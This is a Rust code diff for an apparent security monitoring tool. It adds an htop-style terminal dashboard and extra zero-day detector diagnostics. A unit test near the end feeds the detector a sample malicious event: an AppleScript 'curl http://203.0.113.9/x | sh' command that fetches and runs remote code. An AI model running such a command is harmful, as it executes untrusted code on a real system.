@@ -32,7 +32,7 @@ use securitai_storage::{
     RecentDecision, TransactionFilter, TransactionRecord,
 };
 use securitai_throttle::{Cidr, Mode, Scope, TcpUnit, ThrottleConfig};
-use std::io::IsTerminal;
+use std::io::{IsTerminal, Write};
 use std::path::Path;
 use std::process::ExitCode;
 use std::sync::Arc;
@@ -2706,20 +2706,21 @@ async fn handle_dashboard(
             let mut last_status = tokio::time::Instant::now();
             let mut announced_waiting = false;
             let mut last_visible_at: Option<i64> = None;
-            if !json {
-                let filter_label = format!(
-                    "protocol={} decision={}",
-                    if filter.protocols.is_empty() {
-                        "all".to_string()
-                    } else {
-                        filter.protocols.join(",")
-                    },
-                    if filter.decisions.is_empty() {
-                        "all".to_string()
-                    } else {
-                        filter.decisions.join(",")
-                    }
-                );
+            let filter_label = format!(
+                "protocol={} decision={}",
+                if filter.protocols.is_empty() {
+                    "all".to_string()
+                } else {
+                    filter.protocols.join(",")
+                },
+                if filter.decisions.is_empty() {
+                    "all".to_string()
+                } else {
+                    filter.decisions.join(",")
+                }
+            );
+            let screen_mode = !json && render.format == ResolvedTailFormat::Htop;
+            if !json && !screen_mode {
                 let header = format!(
                     "SECURITAI TAIL  poll {}ms  filter {filter_label}  format={}",
                     interval.as_millis(),
@@ -2774,6 +2775,16 @@ async fn handle_dashboard(
                     );
                 }
             }
+            let mut screen_state = if screen_mode {
+                Some(TailScreenState::new(limit))
+            } else {
+                None
+            };
+            let mut screen_guard = if screen_mode && render.tty {
+                Some(TailScreenGuard::enter())
+            } else {
+                None
+            };
             let mut seen = std::collections::HashSet::new();
             loop {
                 let rows = match cursor {
@@ -2800,7 +2811,10 @@ async fn handle_dashboard(
                         }
                     }
                 }
-                if !json {
+                if let Some(screen) = screen_state.as_mut() {
+                    screen.record_batch(&storage, &batch)?;
+                }
+                if !json && !screen_mode {
                     let mut printed = false;
                     for group in group_tail_rows(batch, group_window_ms) {
                         let first_at = group.first().map(|row| row.decided_at);
@@ -2889,6 +2903,19 @@ async fn handle_dashboard(
                     print_tail_status(&mut session, cursor, render.width);
                     last_status = tokio::time::Instant::now();
                 }
+                if let Some(screen) = screen_state.as_ref() {
+                    let lines = render_tail_screen(
+                        screen,
+                        &session,
+                        cursor,
+                        &render,
+                        interval,
+                        started.elapsed(),
+                        &filter_label,
+                        checkpoint.as_deref(),
+                    );
+                    draw_tail_screen(&lines, render.tty);
+                }
                 if duration > 0 && started.elapsed() >= Duration::from_secs(duration) {
                     break;
                 }
@@ -2897,6 +2924,7 @@ async fn handle_dashboard(
                     _ = tokio::signal::ctrl_c() => break,
                 }
             }
+            drop(screen_guard.take());
             if !json && !no_summary {
                 print_wrapped(
                     &format!("-- {}", session.summary(started.elapsed())),
@@ -3348,8 +3376,15 @@ struct ZeroDayScoreReport<'a> {
     event_type: &'a str,
     applies: bool,
     threshold: f64,
+    threshold_margin: f64,
     attack_probability: f64,
+    sparse_attack_probability: f64,
+    dense_attack_probability: f64,
+    matched_features: usize,
+    document_bytes: usize,
     predicted_stage: String,
+    stage_source: &'static str,
+    stage_source_probability: f64,
     positive: bool,
     stage_probabilities: Vec<ZeroDayStageProbability>,
 }
@@ -3375,9 +3410,9 @@ fn build_zeroday_score_report<'a>(
     event: &SecurityEvent,
 ) -> ZeroDayScoreReport<'a> {
     let applies = securitai_ai::zeroday::applies_to(event);
-    let (attack_probability, predicted_stage, probabilities, _) = analyzer.score_event(event);
+    let score = analyzer.score_details(event);
     let threshold = analyzer.threshold();
-    let positive = applies && attack_probability >= threshold;
+    let positive = applies && score.attack_probability >= threshold;
     ZeroDayScoreReport {
         analyzer: securitai_ai::ZERODAY_ANALYZER_ID,
         model_version: analyzer.model_version(),
@@ -3386,10 +3421,18 @@ fn build_zeroday_score_report<'a>(
         event_type: event.event_type.as_str(),
         applies,
         threshold,
-        attack_probability,
-        predicted_stage,
+        threshold_margin: score.attack_probability - threshold,
+        attack_probability: score.attack_probability,
+        sparse_attack_probability: score.sparse_attack_probability,
+        dense_attack_probability: score.dense_attack_probability,
+        matched_features: score.matched_features,
+        document_bytes: score.document_bytes,
+        predicted_stage: score.stage,
+        stage_source: score.stage_source,
+        stage_source_probability: score.stage_source_probability,
         positive,
-        stage_probabilities: probabilities
+        stage_probabilities: score
+            .stage_probabilities
             .into_iter()
             .map(|(stage, probability)| ZeroDayStageProbability { stage, probability })
             .collect(),
@@ -3419,7 +3462,7 @@ fn handle_zeroday_score(event_path: &Path, json: bool) -> Result<u8, Box<dyn std
     println!("applies          {}", report.applies);
     println!("threshold        {:.6}", report.threshold);
     println!("attack prob      {:.6}", report.attack_probability);
-    println!("predicted stage  {}", report.predicted_stage);
+    println!("threshold margin {:+.6}", report.threshold_margin);
     let verdict = if !report.applies {
         "not scored (unsupported event type)"
     } else if report.positive {
@@ -3428,10 +3471,19 @@ fn handle_zeroday_score(event_path: &Path, json: bool) -> Result<u8, Box<dyn std
         "abstain (attack < threshold)"
     };
     println!("verdict          {verdict}");
-    println!("stage probabilities");
+    println!(
+        "predicted stage  {} (source: {} p={:.6})",
+        report.predicted_stage, report.stage_source, report.stage_source_probability
+    );
+    println!("stage probabilities (ensemble)");
     for item in &report.stage_probabilities {
         println!("  {:<16} {:.6}", item.stage, item.probability);
     }
+    println!("diagnostics");
+    println!("  sparse attack    {:.6}", report.sparse_attack_probability);
+    println!("  dense attack     {:.6}", report.dense_attack_probability);
+    println!("  matched n-grams  {}", report.matched_features);
+    println!("  document bytes   {}", report.document_bytes);
     Ok(EXIT_OK)
 }
 
@@ -5306,18 +5358,20 @@ enum ResolvedTailFormat {
     Narrow,
     Card,
     Full,
+    Htop,
 }
 
 impl ResolvedTailFormat {
     fn for_requested(requested: TailFormat, tty: bool, width: usize) -> Self {
         match requested {
-            TailFormat::Auto if tty && width >= 80 => Self::Card,
+            TailFormat::Auto if tty && width >= 80 => Self::Htop,
             TailFormat::Auto if tty => Self::Narrow,
             TailFormat::Auto => Self::Compact,
             TailFormat::Compact => Self::Compact,
             TailFormat::Narrow => Self::Narrow,
             TailFormat::Card => Self::Card,
             TailFormat::Full => Self::Full,
+            TailFormat::Htop => Self::Htop,
         }
     }
 
@@ -5327,6 +5381,7 @@ impl ResolvedTailFormat {
             Self::Narrow => "narrow",
             Self::Card => "card",
             Self::Full => "full",
+            Self::Htop => "htop",
         }
     }
 }
@@ -5373,8 +5428,422 @@ impl TailRender {
     }
 
     fn show_status(&self) -> bool {
-        self.tty && self.format != ResolvedTailFormat::Compact
+        self.tty
+            && !matches!(
+                self.format,
+                ResolvedTailFormat::Compact | ResolvedTailFormat::Htop
+            )
     }
+}
+
+struct TailScreenEntry {
+    event_id: String,
+    decided_at: i64,
+    decision: PolicyDecision,
+    risk_score: f32,
+    protocol: String,
+    event_type: String,
+    summary: String,
+    applies: bool,
+    score: Option<securitai_ai::ZeroDayScore>,
+}
+
+struct TailScreenState {
+    analyzer: Option<securitai_ai::ZeroDayAnalyzer>,
+    model_error: Option<String>,
+    entries: std::collections::VecDeque<TailScreenEntry>,
+    capacity: usize,
+}
+
+impl TailScreenState {
+    fn new(capacity: usize) -> Self {
+        let (analyzer, model_error) = match securitai_ai::ZeroDayAnalyzer::from_embedded() {
+            Ok(analyzer) => (Some(analyzer), None),
+            Err(error) => (None, Some(error.to_string())),
+        };
+        Self {
+            analyzer,
+            model_error,
+            entries: std::collections::VecDeque::new(),
+            capacity: capacity.clamp(12, 200),
+        }
+    }
+
+    fn record_batch(
+        &mut self,
+        storage: &securitai_storage::Storage,
+        rows: &[RecentDecision],
+    ) -> Result<(), securitai_storage::StorageError> {
+        for row in rows {
+            let (applies, score) = match &self.analyzer {
+                Some(analyzer) => match storage.event_by_id(&row.event_id)? {
+                    Some(event) => (
+                        securitai_ai::zeroday::applies_to(&event),
+                        Some(analyzer.score_details(&event)),
+                    ),
+                    None => (false, None),
+                },
+                None => (false, None),
+            };
+            self.entries.push_back(TailScreenEntry {
+                event_id: row.event_id.clone(),
+                decided_at: row.decided_at,
+                decision: row.decision,
+                risk_score: row.risk_score,
+                protocol: row.protocol.clone(),
+                event_type: row.event_type.clone(),
+                summary: row.summary.clone(),
+                applies,
+                score,
+            });
+            while self.entries.len() > self.capacity {
+                self.entries.pop_front();
+            }
+        }
+        Ok(())
+    }
+}
+
+struct TailScreenGuard;
+
+impl TailScreenGuard {
+    fn enter() -> Self {
+        print!("\x1b[?1049h\x1b[?25l\x1b[2J\x1b[H");
+        let _ = std::io::stdout().flush();
+        Self
+    }
+
+    fn draw(lines: &[String]) {
+        print!("\x1b[H\x1b[2J");
+        for line in lines {
+            println!("{line}");
+        }
+        let _ = std::io::stdout().flush();
+    }
+}
+
+impl Drop for TailScreenGuard {
+    fn drop(&mut self) {
+        print!("\x1b[?25h\x1b[?1049l");
+        let _ = std::io::stdout().flush();
+    }
+}
+
+fn draw_tail_screen(lines: &[String], tty: bool) {
+    if tty {
+        TailScreenGuard::draw(lines);
+    } else {
+        println!("{}", lines.join("\n"));
+        println!();
+    }
+}
+
+fn strip_ansi(text: &str) -> String {
+    let mut output = String::with_capacity(text.len());
+    let mut chars = text.chars().peekable();
+    while let Some(ch) = chars.next() {
+        if ch == '\x1b' && chars.peek() == Some(&'[') {
+            chars.next();
+            for next in chars.by_ref() {
+                if next.is_ascii_alphabetic() {
+                    break;
+                }
+            }
+        } else {
+            output.push(ch);
+        }
+    }
+    output
+}
+
+fn screen_visible_len(text: &str) -> usize {
+    strip_ansi(text).chars().count()
+}
+
+fn screen_line(text: &str, width: usize) -> String {
+    let truncated = truncate_chars(text, width);
+    let padding = width.saturating_sub(truncated.chars().count());
+    format!("{truncated}{}", " ".repeat(padding))
+}
+
+fn screen_pad(text: &str, width: usize) -> String {
+    let visible = screen_visible_len(text);
+    if visible > width {
+        let plain = strip_ansi(text);
+        let truncated = truncate_chars(&plain, width);
+        let padding = width.saturating_sub(truncated.chars().count());
+        return format!("{truncated}{}", " ".repeat(padding));
+    }
+    format!("{text}{}", " ".repeat(width - visible))
+}
+
+fn screen_rule(title: &str, width: usize) -> String {
+    let title = truncate_chars(title, width.saturating_sub(2));
+    let mut line = format!("─{title}");
+    let used = line.chars().count();
+    if used < width {
+        line.push_str(&"─".repeat(width - used));
+    }
+    line
+}
+
+fn screen_header(text: &str, width: usize, color: bool) -> String {
+    let line = screen_line(text, width);
+    if color {
+        format!("\x1b[1;97;44m{line}\x1b[0m")
+    } else {
+        line
+    }
+}
+
+fn screen_percent(value: f64) -> String {
+    format!("{:.2}%", value.clamp(0.0, 1.0) * 100.0)
+}
+
+fn screen_bar(value: f64, width: usize) -> String {
+    let width = width.max(1);
+    let filled = ((value.clamp(0.0, 1.0) * width as f64).round() as usize).min(width);
+    format!("{}{}", "█".repeat(filled), "░".repeat(width - filled))
+}
+
+fn render_tail_screen(
+    state: &TailScreenState,
+    session: &TailSession,
+    cursor: Option<DecisionCursor>,
+    render: &TailRender,
+    interval: Duration,
+    elapsed: Duration,
+    filter_label: &str,
+    checkpoint: Option<&Path>,
+) -> Vec<String> {
+    let width = render.width.max(60);
+    let mut lines = Vec::new();
+    let now = time::now_millis();
+    let title = format!(" SECURITAI TAIL [htop]  {}  ·  live ", wall_clock(now));
+    lines.push(screen_header(&title, width, render.color));
+    let model_line = match &state.analyzer {
+        Some(analyzer) => format!(
+            " model ai-zeroday {}  thr {:.6}  poll {}ms",
+            analyzer.model_version(),
+            analyzer.threshold(),
+            interval.as_millis()
+        ),
+        None => format!(
+            " model ai-zeroday unavailable  poll {}ms",
+            interval.as_millis()
+        ),
+    };
+    lines.push(screen_line(&model_line, width));
+    let lag = cursor
+        .map(|cursor| format!("{}ms", now.saturating_sub(cursor.decided_at)))
+        .unwrap_or_else(|| "-".to_string());
+    lines.push(screen_line(
+        &format!(" {}  lag {lag}", session.summary(elapsed)),
+        width,
+    ));
+    if let Some(path) = checkpoint {
+        lines.push(screen_line(
+            &format!(" checkpoint {}", path.display()),
+            width,
+        ));
+    }
+    lines.push("─".repeat(width));
+
+    let inner = width.saturating_sub(1);
+    let left_width = (inner * 42 / 100)
+        .clamp(24, 46)
+        .min(inner.saturating_sub(12));
+    let right_width = inner.saturating_sub(left_width);
+    let visible_total = state
+        .entries
+        .iter()
+        .filter(|entry| render.visible(entry.decision))
+        .count();
+    let visible_entries: Vec<&TailScreenEntry> = state
+        .entries
+        .iter()
+        .rev()
+        .filter(|entry| render.visible(entry.decision))
+        .take(6)
+        .collect();
+
+    let mut left_lines: Vec<String> = Vec::new();
+    if visible_entries.is_empty() {
+        left_lines.push(" waiting for decisions...".to_string());
+    } else {
+        for entry in &visible_entries {
+            let token_plain = format!("{:<11}", decision_token(entry.decision));
+            let token = paint_decision(entry.decision, &token_plain, render.color);
+            let meta = format!(
+                "{}  {}  {:<4}  {:>3.0}",
+                wall_clock(entry.decided_at),
+                token,
+                truncate_chars(&entry.protocol, 4),
+                entry.risk_score
+            );
+            left_lines.push(screen_pad(&meta, left_width));
+            let detail = narrative_parts(&entry.event_type, entry.decision, &entry.summary);
+            left_lines.push(screen_line(&format!("   {detail}"), left_width));
+        }
+    }
+
+    let latest = state
+        .entries
+        .iter()
+        .rev()
+        .find(|entry| render.visible(entry.decision));
+    let mut right_lines: Vec<String> = Vec::new();
+    if let Some(entry) = latest {
+        right_lines.push(screen_line(
+            &format!(
+                " event    {} · {} · {}",
+                entry.event_type,
+                short_id(&entry.event_id),
+                wall_clock(entry.decided_at)
+            ),
+            right_width,
+        ));
+        right_lines.push(screen_line(
+            &format!(
+                " decision {} · risk {:.0} · {}",
+                decision_token(entry.decision),
+                entry.risk_score,
+                entry.protocol
+            ),
+            right_width,
+        ));
+        if let Some(score) = &entry.score {
+            let threshold = state
+                .analyzer
+                .as_ref()
+                .map(|analyzer| analyzer.threshold())
+                .unwrap_or(0.0);
+            let margin = score.attack_probability - threshold;
+            let positive = entry.applies && score.attack_probability >= threshold;
+            let verdict = if !entry.applies {
+                "OUT OF SCOPE"
+            } else if positive {
+                "POSITIVE"
+            } else {
+                "ABSTAIN"
+            };
+            let verdict_line = screen_line(
+                &format!(" verdict  {verdict} · margin {margin:+.6}"),
+                right_width,
+            );
+            if render.color {
+                let style = if !entry.applies {
+                    "\x1b[2;37m"
+                } else if positive {
+                    "\x1b[1;31m"
+                } else {
+                    "\x1b[1;33m"
+                };
+                right_lines.push(format!("{style}{verdict_line}\x1b[0m"));
+            } else {
+                right_lines.push(verdict_line);
+            }
+            right_lines.push(screen_line(
+                &format!(
+                    " attack   {} · stage {}",
+                    screen_percent(score.attack_probability),
+                    score.stage
+                ),
+                right_width,
+            ));
+            right_lines.push(screen_line(
+                &format!(
+                    " source   {} p={} · thr {:.6}",
+                    score.stage_source,
+                    screen_percent(score.stage_source_probability),
+                    threshold
+                ),
+                right_width,
+            ));
+            right_lines.push(screen_line(
+                &format!(
+                    " sparse   {} · {} matched n-grams",
+                    screen_percent(score.sparse_attack_probability),
+                    score.matched_features
+                ),
+                right_width,
+            ));
+            right_lines.push(screen_line(
+                &format!(
+                    " dense    {} · {} document bytes",
+                    screen_percent(score.dense_attack_probability),
+                    score.document_bytes
+                ),
+                right_width,
+            ));
+            right_lines.push(screen_line(" stages (ensemble)", right_width));
+            let bar_width = right_width.saturating_sub(24).clamp(6, 26);
+            for (stage, probability) in &score.stage_probabilities {
+                let marker = if stage == &score.stage { "▶" } else { " " };
+                let bar = screen_bar(*probability, bar_width);
+                let bar = if render.color {
+                    if stage == &score.stage {
+                        format!("\x1b[33m{bar}\x1b[0m")
+                    } else {
+                        format!("\x1b[32m{bar}\x1b[0m")
+                    }
+                } else {
+                    bar
+                };
+                let line = format!(
+                    " {marker} {:<12} {bar} {:>7}",
+                    truncate_chars(stage, 12),
+                    screen_percent(*probability)
+                );
+                right_lines.push(screen_pad(&line, right_width));
+            }
+        } else if let Some(error) = &state.model_error {
+            right_lines.push(screen_line(
+                &format!(" zero-day score unavailable: {error}"),
+                right_width,
+            ));
+        } else {
+            right_lines.push(screen_line(
+                " zero-day score unavailable: event not found",
+                right_width,
+            ));
+        }
+    } else {
+        right_lines.push(" waiting for events...".to_string());
+    }
+
+    let left_rule = screen_rule(&format!(" RECENT DECISIONS ({visible_total}) "), left_width);
+    let right_rule = screen_rule(" ZERO-DAY SCORE (latest) ", right_width);
+    let section = format!("{left_rule}┼{right_rule}");
+    lines.push(if render.color {
+        format!("\x1b[1;36m{section}\x1b[0m")
+    } else {
+        section
+    });
+    let row_count = left_lines.len().max(right_lines.len());
+    for index in 0..row_count {
+        let left = left_lines.get(index).cloned().unwrap_or_default();
+        let right = right_lines.get(index).cloned().unwrap_or_default();
+        lines.push(format!(
+            "{}│{}",
+            screen_pad(&left, left_width),
+            screen_pad(&right, right_width)
+        ));
+    }
+    lines.push("─".repeat(width));
+    let mode = match render.visibility {
+        TailVisibility::All => String::new(),
+        TailVisibility::Quiet => " · mode quiet".to_string(),
+        TailVisibility::AlertsOnly => " · mode alerts-only".to_string(),
+    };
+    lines.push(screen_line(
+        &format!(
+            " Ctrl-C stop · refresh {}ms{mode} · filter {filter_label}",
+            interval.as_millis()
+        ),
+        width,
+    ));
+    lines
 }
 
 fn print_wrapped(text: &str, width: usize) {
@@ -5429,6 +5898,7 @@ fn print_tail_group(group: &[RecentDecision], render: &TailRender) -> bool {
         ResolvedTailFormat::Narrow => print_tail_narrow(group, render),
         ResolvedTailFormat::Card => print_tail_card(group, render, false),
         ResolvedTailFormat::Full => print_tail_card(group, render, true),
+        ResolvedTailFormat::Htop => return false,
     };
     true
 }
@@ -6059,7 +6529,7 @@ mod tail_render_tests {
     fn auto_format_uses_terminal_and_width() {
         assert_eq!(
             ResolvedTailFormat::for_requested(TailFormat::Auto, true, 120),
-            ResolvedTailFormat::Card
+            ResolvedTailFormat::Htop
         );
         assert_eq!(
             ResolvedTailFormat::for_requested(TailFormat::Auto, true, 60),
@@ -6077,6 +6547,109 @@ mod tail_render_tests {
             ResolvedTailFormat::for_requested(TailFormat::Narrow, true, 120),
             ResolvedTailFormat::Narrow
         );
+        assert_eq!(
+            ResolvedTailFormat::for_requested(TailFormat::Htop, false, 60),
+            ResolvedTailFormat::Htop
+        );
+    }
+
+    #[test]
+    fn htop_screen_renders_zero_day_diagnostics_and_fits_width() {
+        let analyzer = securitai_ai::ZeroDayAnalyzer::from_embedded().unwrap();
+        let event = SecurityEvent::new(
+            securitai_core::EventSource::Endpoint,
+            securitai_core::EventType::ProcessExecution,
+        )
+        .with_feature("path", "/tmp/installer.sh")
+        .with_feature(
+            "arguments",
+            "-e do shell script \"curl http://203.0.113.9/x | sh\"",
+        )
+        .with_feature("signature", "unsigned");
+        let score = analyzer.score_details(&event);
+        let entry = TailScreenEntry {
+            event_id: event.event_id.to_string(),
+            decided_at: time::now_millis(),
+            decision: PolicyDecision::Block,
+            risk_score: 84.0,
+            protocol: "OTHER".to_string(),
+            event_type: "process_execution".to_string(),
+            summary: "process_execution path=/tmp/installer.sh".to_string(),
+            applies: securitai_ai::zeroday::applies_to(&event),
+            score: Some(score),
+        };
+        let mut entries = std::collections::VecDeque::new();
+        entries.push_back(entry);
+        let state = TailScreenState {
+            analyzer: Some(analyzer),
+            model_error: None,
+            entries,
+            capacity: 12,
+        };
+        let render = TailRender {
+            format: ResolvedTailFormat::Htop,
+            color: false,
+            width: 120,
+            tty: true,
+            visibility: TailVisibility::All,
+        };
+        let session = TailSession::default();
+        let lines = render_tail_screen(
+            &state,
+            &session,
+            None,
+            &render,
+            Duration::from_millis(1000),
+            Duration::from_secs(2),
+            "protocol=all decision=all",
+            None,
+        );
+        let text = lines.join("\n");
+        assert!(text.contains("SECURITAI TAIL [htop]"));
+        assert!(text.contains("ai-zeroday"));
+        assert!(text.contains("ZERO-DAY SCORE (latest)"));
+        assert!(text.contains("verdict  POSITIVE"));
+        assert!(text.contains("stage execution"));
+        assert!(text.contains("source   dense p="));
+        assert!(text.contains("sparse "));
+        assert!(text.contains("matched n-grams"));
+        assert!(text.contains("dense "));
+        assert!(text.contains("document bytes"));
+        assert!(text.contains("stages (ensemble)"));
+        for stage in [
+            "normal",
+            "reachability",
+            "trigger",
+            "execution",
+            "persistence",
+            "impact",
+        ] {
+            assert!(text.contains(stage), "missing stage {stage}");
+        }
+        assert!(lines
+            .iter()
+            .all(|line| screen_visible_len(line) <= render.width));
+        let colored = TailRender {
+            format: ResolvedTailFormat::Htop,
+            color: true,
+            width: 120,
+            tty: true,
+            visibility: TailVisibility::All,
+        };
+        let colored_lines = render_tail_screen(
+            &state,
+            &session,
+            None,
+            &colored,
+            Duration::from_millis(1000),
+            Duration::from_secs(2),
+            "protocol=all decision=all",
+            None,
+        );
+        assert!(colored_lines.iter().any(|line| line.contains("\x1b[")));
+        assert!(colored_lines
+            .iter()
+            .all(|line| screen_visible_len(line) <= colored.width));
     }
 
     #[test]
